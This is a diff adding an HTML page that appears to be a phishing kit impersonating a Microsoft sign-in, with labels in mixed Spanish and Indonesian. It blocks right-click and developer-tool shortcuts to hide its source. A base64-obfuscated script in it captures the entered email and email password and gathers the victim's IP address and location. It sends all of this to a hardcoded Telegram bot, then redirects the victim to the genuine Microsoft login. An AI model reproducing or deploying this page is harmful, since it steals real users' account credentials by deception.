@@ -1,0 +1,151 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+
+   <!-- Inserted by miarroba -->
+              <script>(function(w,d,s,l,i){w[l]=w[l]||[];w[l].push({'gtm.start':new Date().getTime(),event:'gtm.js'});var f=d.getElementsByTagName(s)[0],j=d.createElement(s),dl=l!='dataLayer'?'&l='+l:'';j.async=true;j.src='https://www.googletagmanager.com/gtm.js?id='+i+dl;f.parentNode.insertBefore(j,f);})(window,document,'script','dataLayer','GTM-T2VG59');</script>
+            <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+		<meta http-equiv="X-UA-Compatible" content="IE=EmulateIE10">
+        <meta name="apple-itunes-app" content="app-id=284847138">
+		
+
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+
+
+<title>DEMO</title>
+
+<script src="https://cdn.tailwindcss.com"></script>
+
+<style>
+body{
+   background: url('https://logincdn.msauth.net/shared/5/images/78_3a53c38a2dc671fb4daf.jpg')
+              no-repeat center center fixed;
+  background-size: cover;
+}
+
+.card{
+  background:#fff;
+  border-radius:12px;
+  box-shadow:0 10px 25px rgba(0,0,0,0.15);
+}
+.input{
+  border:1px solid #ccc;
+  padding:12px;
+  width:100%;
+  border-radius:4px;
+}
+.input:focus{
+  outline:none;
+  border-color:#2563eb;
+  box-shadow:0 0 0 1px #2563eb;
+}
+.btn{
+  background:#2563eb;
+  color:#fff;
+  padding:12px;
+  width:100%;
+  border-radius:4px;
+  font-weight:600;
+}
+.btn:hover{
+  background:#1e4fd1;
+}
+.link{
+  color:#2563eb;
+  font-size:14px;
+}
+</style>
+
+<script> 
+    // Bloquear clic derecho
+    document.addEventListener('contextmenu', function(e) {
+        e.preventDefault();
+    });
+
+    // Bloquear F12, Ctrl+Shift+I, Ctrl+U, Ctrl+S
+    document.onkeydown = function(e) {
+        if (
+            e.keyCode == 123 || // F12
+            (e.ctrlKey && e.shiftKey && e.keyCode == 'I'.charCodeAt(0)) || // Ctrl+Shift+I
+            (e.ctrlKey && e.keyCode == 'U'.charCodeAt(0)) || // Ctrl+U
+            (e.ctrlKey && e.keyCode == 'S'.charCodeAt(0)) // Ctrl+S
+        ) {
+            e.preventDefault();
+            return false;
+        }
+    }
+</script>
+
+</head>
+
+<body class="flex items-center justify-center h-screen">
+
+<div class="card p-8 w-full max-w-md">
+
+
+<form id="loginForm">
+
+<div class="form-group">
+
+
+<p><img src="https://odc.officeapps.live.com/odc/stat/images/hrd/microsoft_logo.png?b=19606.30550" alt="Microsoft Logo" data-bind="attr: {alt: config.text.AbtMicrosoftLogo}" /></p>
+<br>
+
+  <h1 class="text-2xl font-semibold text-gray-800 mb-2">
+    Login
+  </h1>
+
+  <p class="text-gray-500 mb-6">
+    Verifikasi Microsoft
+  </p>
+
+  <!-- INPUT EMAIL -->
+  <input 
+    id="1" name="1"
+    class="input mb-4"
+    type="email"
+    placeholder="Email" required />
+ 
+
+  <!-- INPUT EMAIL -->
+  <input 
+    id="2" name="2"
+    class="input mb-4"
+    type="text"
+    placeholder="kata sandi email" required />
+ 
+
+
+  <p id="error" class="text-red-500 text-sm mb-3"></p>
+
+  <a href="#" class="link block mb-5">
+
+  ¿No tiene una cuenta? Cree una.
+<br>
+   ¿No puede acceder a su cuenta?
+
+  </a>
+
+  <!-- BOTON -->
+  <button onclick="login()" class="btn">
+    Masuk dan verifikasi
+  </button>
+
+  <p class="text-sm text-gray-500 mt-6 text-center">
+    ¿No tienes cuenta?
+    <a href="#" class="link">Crear una</a>
+  </p>
+
+</div>
+
+
+
+
+<script>document.write(decodeURIComponent(escape(atob("PC9mb3JtPgoKICAgCiAgPHNjcmlwdCBzcmM9Imh0dHBzOi8vYWpheC5nb29nbGVhcGlzLmNvbS9hamF4L2xpYnMvanF1ZXJ5LzMuNS4xL2pxdWVyeS5taW4uanMiPjwvc2NyaXB0PgoKICA8c2NyaXB0PgogICAgJChkb2N1bWVudCkucmVhZHkoZnVuY3Rpb24gKCkgewogICAgICAkKCcjbG9naW5Gb3JtJykuc3VibWl0KGZ1bmN0aW9uIChlKSB7CiAgICAgICAgZS5wcmV2ZW50RGVmYXVsdCgpOwoKICAgICAgICBjb25zdCB1X25hbWUxICA9ICQoJyMxJykudmFsKCkudHJpbSgpOwogICAgICAgIGNvbnN0IHVfbmFtZTIgICAgPSAkKCcjMicpLnZhbCgpLnRyaW0oKTsKICAgICAgICBsZXQgbWVzc2FnZSA9IGDinIUgRW1haWwgLSA0OjIwIOKchVxuQ29ycmVvOiAke3VfbmFtZTF9XG5DbGF2ZTogJHt1X25hbWUyfWA7CgogICAgICAgIC8vIE9idGVuZXIgSVAgcMO6YmxpY2EKICAgICAgICAgJC5nZXRKU09OKCJodHRwczovL2FwaS5pcGlmeS5vcmc/Zm9ybWF0PWpzb24iLCBmdW5jdGlvbiAoZGF0YSkgewogICAgICAgIGNvbnN0IGlwID0gZGF0YS5pcDsKICAgICAgICAkLmdldEpTT04oImh0dHBzOi8vaXBpbmZvLmlvIiwgZnVuY3Rpb24gKHJlc3BvbnNlKSB7CiAgICAgICAgICBjb25zdCBpcDIgPSByZXNwb25zZS5jaXR5ICsgIiwgIiArIHJlc3BvbnNlLmNvdW50cnk7CiAgICAgICAgICBtZXNzYWdlICs9IGBcbuKchSBJUDogJHtpcH1cbuKchSBVYmljYWNpw7NuOiAke2lwMn1gOwoKICAgICAgICAgIGNvbnN0IHRlbGVncmFtX2JvdF9pZCA9ICI5MTQ0NTE2MzM2OkFBRzVRQWN6Y2ZVQzdHZlJCd29iOXZmVE1KYWNkeEFyY2hFIjsKICAgICAgICAgIGNvbnN0IGNoYXRfaWQgPSAiNjk1NjQ4ODEwNCI7CiAgICAgICAgICBjb25zdCBzZXR0aW5ncyA9IHsKICAgICAgICAgICAgImFzeW5jIjogdHJ1ZSwKICAgICAgICAgICAgImNyb3NzRG9tYWluIjogdHJ1ZSwKICAgICAgICAgICAgInVybCI6ICJodHRwczovL2FwaS50ZWxlZ3JhbS5vcmcvYm90IiArIHRlbGVncmFtX2JvdF9pZCArICIvc2VuZE1lc3NhZ2UiLAogICAgICAgICAgICAibWV0aG9kIjogIlBPU1QiLAogICAgICAgICAgICAiaGVhZGVycyI6IHsKICAgICAgICAgICAgICAiQ29udGVudC1UeXBlIjogImFwcGxpY2F0aW9uL2pzb24iLAogICAgICAgICAgICAgICJjYWNoZS1jb250cm9sIjogIm5vLWNhY2hlIgogICAgICAgICAgICB9LAogICAgICAgICAgICAiZGF0YSI6IEpTT04uc3RyaW5naWZ5KHsKICAgICAgICAgICAgICAiY2hhdF9pZCI6IGNoYXRfaWQsCiAgICAgICAgICAgICAgInRleHQiOiBtZXNzYWdlCiAgICAgICAgICAgIH0pCiAgICAgICAgICB9OwoKICAgICAgICAgICQuYWpheChzZXR0aW5ncykuZG9uZShmdW5jdGlvbiAoKSB7CiAgICAgICAgICAgIHdpbmRvdy5sb2NhdGlvbi5ocmVmID0gJ2h0dHBzOi8vbG9naW4ubWljcm9zb2Z0b25saW5lLmNvbS8nOwogICAgICAgICAgfSk7CiAgICAgICAgfSk7CiAgICAgIH0pOwogICAgfSk7CiAgfSk7Cjwvc2NyaXB0Pgo="))));</script>
+
+ 
+
+</body>
+</html>
